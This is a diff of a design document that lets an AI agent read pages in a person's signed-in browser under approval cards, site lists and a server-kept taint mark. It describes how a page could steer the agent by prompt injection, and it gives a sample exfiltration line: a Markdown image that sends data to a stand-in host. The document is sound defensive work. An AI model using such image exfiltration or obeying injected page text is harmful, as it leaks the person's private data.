@@ -40,8 +40,8 @@ Extensions installed from a browser store are updated by the browser.
 A member's model is a locked-down `claude -p` whose only tools are those of FreeDuet's bridge (`openbot/agent-freeduet/freeduet/bridge/`), and each passes the server's gate ([THREAT_MODEL.md](../THREAT_MODEL.md), "Trust boundaries"). `bsk mcp` added to the CLI beside the bridge would be a path around the gate. So:
 
 - The bridge does not change. The new tools are **server tools**, like `programs_*` ([programs-on-your-computer.md](programs-on-your-computer.md)), and reach the model as every other server tool does.
-- The member never gets `bsk mcp`, the skill, a shell on the person's computer, a session id or a free argument to `bsk`.
-- FreeDuet never runs `bsk install-skill` (it writes into an agent's configuration directory, which FreeDuet never opens) or `bsk doctor`. If the person installed the skill for another agent, `bsk` itself updates that copy when its daemon or a session starts (README, "Updating"); S0 checks whether this can be switched off.
+- This design gives the member no `bsk mcp`, no skill, no session id and no free argument to `bsk`, and it adds no shell.
+- FreeDuet never runs `bsk install-skill` (it writes into an agent's configuration directory, which FreeDuet never opens) or `bsk doctor`. `bsk` itself also writes there: when its daemon starts and on `bsk session start`, it updates copies of its skill that it finds in agents' folders under the home directory (`daemon/start.rs`, `cli/session.rs`). So a condition of building the helper: it runs every `bsk` process with a home directory of its own, with the variables that move an agent's folder (`HERMES_HOME`, `KIMI_CODE_HOME`, `DSH_HOME`) unset, so that nothing is written into the person's Claude CLI configuration directory or another agent's. The helper does not look into those directories to decide. `bsk` takes the home directory from the `dirs` library, and on Windows an environment variable may not move it: if S0 finds no way there, the helper is not built for Windows until there is one.
 
 ### 2.2 A helper on the person's computer
 
@@ -56,7 +56,7 @@ One difference from the programs helper has to be said: `bsk`'s daemon **does li
 | `status` | `bsk browsers` | read | no |
 | `open` (one `http` or `https` address) | `bsk session start --browser <pinned>` if needed, then `bsk navigate` | write | **every time** |
 | `read` | `bsk observe`, without hover probing | read | no |
-| `export` (slice S5) | the loaded table or list, as CSV or JSON, saved in the member's own workspace | read | no |
+| `export` (slice S5) | the loaded table or list, as CSV or JSON, saved in the member's own workspace | write | **every time** |
 | `close` | `bsk session stop` | read | no |
 
 Not offered: click, fill, press, select, drag, hover, scroll, upload, download, evaluate, dialog answers, tab borrow, request for help, network capture, request rules and replay, recipes, recording, video, screenshot, raw HTML, incognito, remote mode. A page that opens a native dialog ends the session.
@@ -67,7 +67,7 @@ Not offered: click, fill, press, select, drag, hover, scroll, upload, download, 
 
 `sites` is the list of web addresses the person typed when switching on. `open` outside the list is refused.
 
-The warning, to be written in all twelve languages: the member will see the pages you are signed in to in that browser profile; what it reads goes to the model that runs the member and stays in the conversation; a page can carry text that tries to steer the member; opening a page can itself change something on a site; use a browser profile made for this, sign in there only to what the member needs, and never open FreeDuet in it.
+The warning, to be written in all twelve languages: the member will see the pages you are signed in to in that browser profile; what it reads goes to the model that runs the member and stays in the conversation; a page can carry text that tries to steer the member; opening a page can itself change something on a site; some sites' terms forbid automated use of an account and may restrict or close it; use a browser profile made for this, sign in there only to what the member needs, and never open FreeDuet in it.
 
 **The separate profile.** The person creates it, installs the extension only there and signs in there again to the accounts they want. BrowserSkill can name a connected browser instance (`--browser`); it cannot show FreeDuet that the profile is separate. FreeDuet pins one instance and says in the warning what it cannot check.
 
@@ -78,15 +78,17 @@ By the server and the helper, not by the member's prompt:
 1. The server has tools for the operations of section 2.3 and no others. A click has no tool to arrive through.
 2. The wire format is a closed, strict type of those operations. The helper rejects anything else and builds each argument list itself; an address that is not `http` or `https` is rejected.
 3. The server checks `open`: the address is in the person's site list; it is not loopback, a private or link-local range, or FreeDuet's own address.
-4. After `open` and on each `read`, the helper reports the page's current address. When it is outside the site list the server drops the text and ends the session. A redirect, or the person moving the window, is caught here before the model sees the page.
+4. After `open` and on each `read`, the helper reports the address of the top page **and of every frame whose text is in the reply**. A top page outside the site list means the server drops the text and ends the session; a frame outside the list has its text dropped. This matters because BrowserSkill reaches frames of other sites, those in a separate process included (`chromium-cdp.ts`, `frame-graph.ts`). Whether `bsk observe` says which text came from which frame was not established. S0 checks it; if it does not, the list governs the top page only, and S3 does not start until the maintainer has accepted that or another way is found.
 
 What this does **not** make true: that nothing changes on the site. Opening an address is a request with the person's cookies, the page's own scripts run, and a site may mark a message read, or act on a one-click link. That is why each `open` has a card showing the whole address.
+
+Nor does it make the use allowed by the site. Acting with the person's logins, reading included, may break the terms of a site, social sites in particular, and the account may be restricted. Other sites' rules are not a setting ("The person decides"): the warning says it, and no switch of FreeDuet lifts it.
 
 **The member computer's network rules do not cover this.** `openbot/agent-computer/src/egress.ts` filters the connections of a member's computer. The person's browser is outside it. The server can use `egressDecision` on the address it is asked to open, but it resolves names from its own side and sees no redirect or sub-resource in the browser. It is a check on the address, not a network boundary.
 
 ### 2.6 The gate and the cards
 
-- A new prefix, `person-browser/`, is added to `alwaysAskReason` (`freeduet/always-ask.ts`) for `open`, as `programs/` is, before the line that treats a member's own computer apart. An `always_ask` outcome is not lifted by Full access in either setting (`approvals/service.ts` asks for Full access only when there is no such reason), is not answered by a saved rule, and offers no "Always allow". A team rule that hands the action over is stricter and still wins.
+- A new prefix, `person-browser/`, is added to `alwaysAskReason` (`freeduet/always-ask.ts`) for `open` and `export`, as `programs/` is, before the line that treats a member's own computer apart. An `always_ask` outcome is not lifted by Full access in either setting (`approvals/service.ts` asks for Full access only when there is no such reason), is not answered by a saved rule, and offers no "Always allow". A team rule that hands the action over is stricter and still wins.
 - The prefix must **not** enter `NOT_ACCOUNT_ACTIONS` (`approvals/policy.ts`), so the payment, credential and security words are read on the address: a match hands the page to the person instead of opening it. Some harmless pages (a billing report) will be caught. The words are a list, not a proof: a payment page whose address has none of them is opened after its ordinary card.
 - `^person-browser\/` joins `NOT_FROM_HERE` (`approvals/remote-answer.ts`): a remote session can neither allow nor deny the card.
 - With the operations of section 2.3, FreeDuet sends no click and no typed text to the person's browser, so it has no way there to press Send, Pay or Publish, or to type a password. What a visit does by itself is the limit of section 2.5.
@@ -97,13 +99,26 @@ What this does **not** make true: that nothing changes on the site. Opening an a
 
 The card on `open` does not cover what a misled member does next with its other tools. Some of them need no card today: a command in its own computer, a page in its own browser, a new email to an address the person typed (D27), and everything Full access or a saved "Always allow" lifts. So a page read with the person's logins could leave through them.
 
-The rule to build **before** any page reaches a model: once a conversation has received text from the person's browser, for the rest of that conversation and in every hand-off made from it, Full access, saved "Always allow", the typed-address send and a routine's own switch do not apply, and every tool that writes or sends outside (commands, connector calls, and navigation and page reads of the member's computer included, although some are reads) shows a card. The mark is kept by the server, never by the model. It does not follow text the member copied into a file, a note or memory and read in another conversation.
+**The reply is an exit too.** The app draws a member's Markdown with Streamdown, and `openbot/app/src/lib/markdown.tsx` replaces only links. Streamdown 2.6.0 allows images from any address by default, and the page's content policy (`openbot/app/index.html`) limits only frames. A reply that holds `![](https://elsewhere.example/?d=...)` would send `d` out the moment it is drawn, with no tool and no card. A chat channel may also fetch a link to show a preview of it.
 
-This needs new code in the gate: today `alwaysAskReason` and `decideAction` hold a read to such a card only for programs.
+The rule to build **before** any page reaches a model. Once a conversation has received text from the person's browser, it is marked, for the rest of that conversation and for every hand-off made from it:
+
+- Full access, saved "Always allow", the typed-address send and a routine's own switch do not apply.
+- Every tool that writes or sends outside shows a card, and so do connector reads and navigation and page reads of the member's computer, although they are reads: an address or a search term can carry text out.
+- In the app, nothing is loaded from an address outside FreeDuet for that conversation: no remote image, including one in a generated component; a link is shown as plain text with its whole address; a page or picture file made there is downloaded, not previewed. Test: `openbot/app/tests/person-browser-no-remote-content.test.tsx`.
+- Its text is not sent to a chat channel or in a notification; a fixed sentence with no link says to open FreeDuet. Test: `openbot/server/tests/person-browser-channel-text.integration.test.ts`.
+- An automatic memory run does not run over it, so its page text is not copied into memory by itself.
+- A later change of engine, and the server's own short model jobs on it (titles, routing, summaries), stay on the engines allowed for this feature (open decision 4), so the history does not go to a free engine.
+
+The mark is kept by the server, never by the model, and is set before the text is handed over.
+
+An exported file holds page text outside any conversation. So the first `export` also marks **the member's computer**: every conversation of that member for that person is marked from then on, until the person, in their own session, clears the files and the mark.
+
+This needs new code in the gate and the app: today `alwaysAskReason` and `decideAction` hold a read to such a card only for programs. What the mark does not follow: text the member wrote into a note or a shared file and that another member reads, a process already running on the member's computer when a file is exported, and what the person copies or clicks themselves.
 
 ### 2.8 Runs nobody watches
 
-The rule of programs applies (`programs/own-turn.ts`, which reuses `settings-in-chat/own-turn.ts`): a routine, a trigger, a check-in, background research, a memory run, a remote session, the forward hop of a hand-off, an untraced hand-off and a turn from the microphone are refused before any card. `person-browser/` tools are never liftable by the routine switch (D408). A routine could only use the browser through a switch of its own, which D430 does not give and this design does not build. One effect to know: Iris cannot hand a browser task to Jules or Mark; the person writes to them directly.
+The rule of programs applies (`programs/own-turn.ts`, which reuses `settings-in-chat/own-turn.ts`): a routine, a trigger, a check-in, background research, a memory run, a remote session, the forward hop of a hand-off, an untraced hand-off and a turn from the microphone are refused before any card. A message from a chat channel counts as the person's own turn there (`settings-in-chat/own-turn.ts`), and its card can be allowed from that chat (`delivery/opentag-agent.ts`, `decideFromCard`). For this feature both are **refused at first**: a turn that came from a channel gets no `person-browser/` tool call, and a channel answer cannot allow one of its cards (it can refuse it). The server needs a mark of its own for a channel turn (slice S1). `person-browser/` tools are never liftable by the routine switch (D408). A routine could only use the browser through a switch of its own, which D430 does not give and this design does not build. One effect to know: Iris cannot hand a browser task to Jules or Mark; the person writes to them directly.
 
 ### 2.9 Audit
 
@@ -116,27 +131,28 @@ BrowserSkill has its own operation audit, off by default, kept by the daemon; th
 | # | Risk | Mitigation | What is left |
 |---|---|---|---|
 | 1 | The member acts, or reads, with the person's accounts | Off by default; per member; a separate profile; a site list; no click or type; a card for each page | A site acts on a visit; the person signs in to more than needed |
-| 2 | A page steers the member (prompt injection) | The rule of section 2.7; the server's untrusted-content notice on what is returned | A member can still be misled in what it answers; copied text outlives the mark |
+| 2 | A page steers the member (prompt injection), and data leaves through a tool, a reply or a file | The rule of section 2.7; the server's untrusted-content notice on what is returned | A member can still be misled in what it answers; copied text outlives the mark |
 | 3 | Private page text leaves the computer | It goes to the member's model. Open decision 4: subscription logins only | The provider receives it; it stays in the conversation |
 | 4 | The extension can read and change any page of its profile, and its store version updates by itself | Install it only in the separate profile; helper pins the version it was checked with and stops on another | A bad release has that whole profile |
 | 5 | `bsk` replaces its own program from a manifest that carries its own checksum | `BSK_AUTO_UPDATE=off`; a pinned release; the helper refuses another version | The person can update it by hand; the check for a new release may still call out (S0) |
 | 6 | Another program on the computer, or a member's container that reaches loopback, poses as the browser or drives the daemon | Pairing required; one pinned instance; own `BSK_HOME` and port | A program running as the person can drive `bsk` with or without FreeDuet; container reach was not tried |
-| 7 | A redirect or link leads to another site, the home network or FreeDuet itself | Site list, address check, check of the current address before text reaches the model; FreeDuet never opened in that profile | The request has already been made; sub-resources are not filtered |
+| 7 | A redirect or a frame leads to another site, the home network or FreeDuet itself | Site list, address check, check of the top page and of each frame before text reaches the model (S0); FreeDuet never opened in that profile | The request has already been made; sub-resources are not filtered |
 | 8 | Secrets shown on a page are read | Password fields are masked by BrowserSkill; the server masks what looks like a key or a token before the member gets it (new code) | A code or key that does not look like one |
 | 9 | Jules and Mark already read the open web, where hostile text arrives | Section 2.7 applies to the whole conversation; the site list | The same text could reach them before the switch is used |
+| 10 | A site's terms forbid this use of the account | Said in the warning; only the sites the person listed; open decision 9 | The account can be restricted |
 
 ## 4. Slices, in order
 
-Each is one small pull request. S1 to S4 change approvals or stored data and each needs an independent review.
+Each is one small pull request. S1 to S5 change approvals or stored data and each needs an independent review.
 
 | Slice | What | Done when |
 |---|---|---|
-| S0 | A trial by hand on the person's computer with a pinned release, no FreeDuet code: pairing required, instance pinned, `observe` output and masking, `navigate` from the CLI without a shared-control context, auto-update off and what is still called, and that no agent's configuration directory is written | Results written under "Built so far" |
-| S1 | The gate: the `person-browser/` prefix, always-ask on `open`, the safety words, remote refusal, own-turn refusal, audit types, the switch and its route. Fake broker, no helper | Tests through the real gate fail without it, Full access and a routine switch included |
-| S2 | The mark of section 2.7 | Tests through the real gate: after a read, a Full access command and a typed-address email both show a card |
-| S3 | Broker and helper: `status`, `open`, `read`, `close`, site and address checks | Tests with a fake `bsk`; then a live run |
+| S0 | A trial by hand on the person's computer with a pinned release, no FreeDuet code: pairing required, instance pinned, `observe` output and masking, `navigate` from the CLI without a shared-control context, auto-update off and what is still called; a home directory of its own on Windows, so that no agent's configuration directory is written; whether `observe` gives each frame's origin | Results written under "Built so far" |
+| S1 | The gate: the `person-browser/` prefix, always-ask on `open`, the safety words, remote refusal, own-turn refusal, channel refusal, audit types, the switch and its route. Fake broker, no helper | Tests through the real gate fail without it, Full access and a routine switch included |
+| S2 | The mark of section 2.7 | Tests through the real gate: after a read, a Full access command, a typed-address email, a tool with a saved "Always allow", a tool in a hand-off made from the conversation and a connector read each show a card; the two tests named in section 2.7 for the app and the channels; a memory run and a free engine get none of the history |
+| S3 | Broker and helper: `status`, `open`, `read`, `close`, site, address and frame checks; a home of its own for `bsk`; the server masks what looks like a key or token before the member gets it | Tests with a fake `bsk`; `openbot/server/tests/person-browser-secret-masking.test.ts` (keys built at run time); then a live run |
 | S4 | The settings screen, the warning in twelve languages, "off now", the prompts of Jules and Mark | Checked at desktop and phone width; team evals: new cases for both, hostile page included, and the existing Jules and Mark cases |
-| S5 | `export` | A loaded table saved as a file, with its coverage said |
+| S5 | `export`, with its card, the same masking and the mark on the member's computer | A loaded table saved as a file, with its coverage said; a new conversation of that member shows a card before the file can be sent |
 
 ## 5. Open decisions
 
@@ -149,6 +165,8 @@ Each is one small pull request. S1 to S4 change approvals or stored data and eac
 | 5 | Hand-off from Iris | refused; allowed when traced to the person's typed message | refused at first | Same rule as programs; less to get wrong |
 | 6 | Extension | from the store; a build loaded by hand | store, with a version check | A hand-loaded build gets no security fixes |
 | 7 | Scrolling to load more | no; yes | no at first | Scrolling runs the site's scripts and can mark items as seen |
+| 8 | Chat channels | turns and allows refused; allowed as in the app | refused at first | A card answered in a chat is weaker than one at the computer |
+| 9 | Sites whose terms forbid automated use | read each listed site's terms before the first live run and refuse those that forbid it; warning only | read and refuse | Other sites' rules are not a setting |
 
 ## 6. Not verified
 
